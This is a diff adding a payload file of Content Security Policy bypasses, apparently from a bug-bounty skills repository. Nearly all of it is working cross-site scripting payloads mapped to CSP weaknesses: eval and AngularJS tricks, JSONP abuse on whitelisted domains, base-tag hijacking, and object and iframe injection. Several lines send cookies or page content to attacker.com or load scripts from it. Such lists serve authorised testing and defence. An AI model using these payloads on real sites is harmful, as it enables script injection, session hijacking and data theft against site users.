@@ -1,0 +1,138 @@
+# CSP Bypass Payloads — claude-cybersecurity-skills
+# Map each CSP weakness to working bypass
+
+# =============================================================================
+# Bypass 1: CSP has 'unsafe-eval' → string-to-function paths
+# =============================================================================
+# Use setTimeout / Function constructor / eval with strings
+<img src=x onerror="setTimeout`alert\x281\x29`">
+<img src=x onerror="(new Function('alert(1)'))()">
+<img src=x onerror="setInterval(atob('YWxlcnQoMSk='),1000)">
+
+# =============================================================================
+# Bypass 2: CSP has 'unsafe-inline' (rare, but check)
+# =============================================================================
+<script>alert(1)</script>
+<img src=x onerror=alert(1)>
+
+# =============================================================================
+# Bypass 3: script-src 'self' + AngularJS on page + 'unsafe-eval'
+# =============================================================================
+{{constructor.constructor('alert(1)')()}}
+{{$on.constructor('alert(1)')()}}
+{{$eval.constructor('alert(1)')()}}
+
+# =============================================================================
+# Bypass 4: script-src 'self' + JSONP endpoint on whitelisted domain
+# =============================================================================
+# Whitelisted: https://accounts.google.com
+<script src="https://accounts.google.com/o/oauth2/revoke?callback=alert(1)"></script>
+
+# Whitelisted: https://api.facebook.com
+<script src="https://api.facebook.com/method/users.getStandardInfo?callback=alert(1)"></script>
+
+# Whitelisted: https://www.youtube.com
+<script src="https://www.youtube.com/oembed?url=https%3A%2F%2Fwww.youtube.com%2Fwatch%3Fv%3DdQw4w9WgXcQ&format=json&callback=alert(1)"></script>
+
+# Other JSONP endpoints — see https://github.com/zigoo0/JSONBee
+# Search: "jsonp callback alert" on the whitelisted domain
+
+# =============================================================================
+# Bypass 5: script-src without 'self' but with whitelist
+# =============================================================================
+# If https://www.google.com is whitelisted, abuse google-analytics or similar:
+<script src="https://www.google-analytics.com/some-collector?...&callback=alert"></script>
+
+# Look for CDNs that host outdated AngularJS or other "trusted" libs:
+<script src="https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.6.1/angular.min.js"></script>
+<div ng-app ng-csp>{{constructor.constructor('alert(1)')()}}</div>
+
+# =============================================================================
+# Bypass 6: base-uri not restricted + script-src 'self' (relative scripts)
+# =============================================================================
+<base href="https://attacker.com/">
+<script src="malicious.js"></script>
+# The base tag retargets relative URLs to attacker
+
+# =============================================================================
+# Bypass 7: dangling markup attack (when no script execution allowed)
+# =============================================================================
+# Use forms/images to exfiltrate via attribute injection — needs partial control
+<img src='https://attacker.com/log?
+... legitimate content here will be captured as URL ...
+'><div>
+
+# =============================================================================
+# Bypass 8: object-src not 'none' (most CSPs miss this)
+# =============================================================================
+<object data="data:text/html,<script>alert(1)</script>"></object>
+<embed src="data:text/html,<script>alert(1)</script>">
+
+# =============================================================================
+# Bypass 9: nonce-based CSP — token reuse if reflected
+# =============================================================================
+# Find any reflected nonce in HTML, then inject script with that nonce
+# e.g., script-src 'nonce-abc123' + parameter reflects "abc123":
+<script nonce="abc123" src="https://attacker.com/x.js"></script>
+
+# =============================================================================
+# Bypass 10: hash-based CSP with weak hash + script reflection
+# =============================================================================
+# If sha256-... of script "alert(1)" is allowed, you can inline alert(1) verbatim
+
+# =============================================================================
+# Bypass 11: missing 'strict-dynamic' allows chained loaders
+# =============================================================================
+# With 'strict-dynamic', script that loads more scripts inherits trust
+# If you can inject inside ANY trusted script, you chain:
+<script>document.createElement('script').src='https://attacker.com/x.js'</script>
+
+# =============================================================================
+# Bypass 12: form-action not restricted → CSRF-like exfiltration
+# =============================================================================
+<form action="https://attacker.com/log" method="POST">
+  <input name="cookie" value="">
+</form>
+# Inject JS into form auto-submit
+
+# =============================================================================
+# Bypass 13: connect-src wildcard or absent → fetch to attacker
+# =============================================================================
+# Inside any XSS, if connect-src allows external:
+<img src=x onerror="fetch('https://attacker.com/?c='+document.cookie)">
+
+# =============================================================================
+# Bypass 14: report-uri / report-to as leak channel (rare, indirect)
+# =============================================================================
+# If you can force a CSP report, may leak some context
+
+# =============================================================================
+# Bypass 15: Iframe sandbox-allows-* attack
+# =============================================================================
+<iframe sandbox="allow-scripts" srcdoc="<script>alert(1)</script>"></iframe>
+
+# =============================================================================
+# Bypass 16: SVG / use element fetch
+# =============================================================================
+<svg><use href="https://attacker.com/x.svg#x" /></svg>
+
+# =============================================================================
+# Bypass 17: ServiceWorker takeover (if PWA, with /sw.js writable)
+# =============================================================================
+<script>
+navigator.serviceWorker.register('/sw.js?'+Math.random())
+</script>
+# (only if sw.js is reachable + you can poison it)
+
+# =============================================================================
+# Notes for hunters
+# =============================================================================
+# 1. Get the CSP first: `curl -sI URL | grep -i content-security-policy`
+# 2. Run through https://csp-evaluator.withgoogle.com/
+# 3. Match the weakness to the bypass above
+# 4. Test in target browser (Chrome may differ from Firefox)
+# 5. Include working CSP bypass in BB report — many programs require it for XSS impact
+
+# Tools
+# https://github.com/CRYPTOCAT/csp-bypass-cheatsheet
+# https://csp.withgoogle.com/docs/strict-csp.html
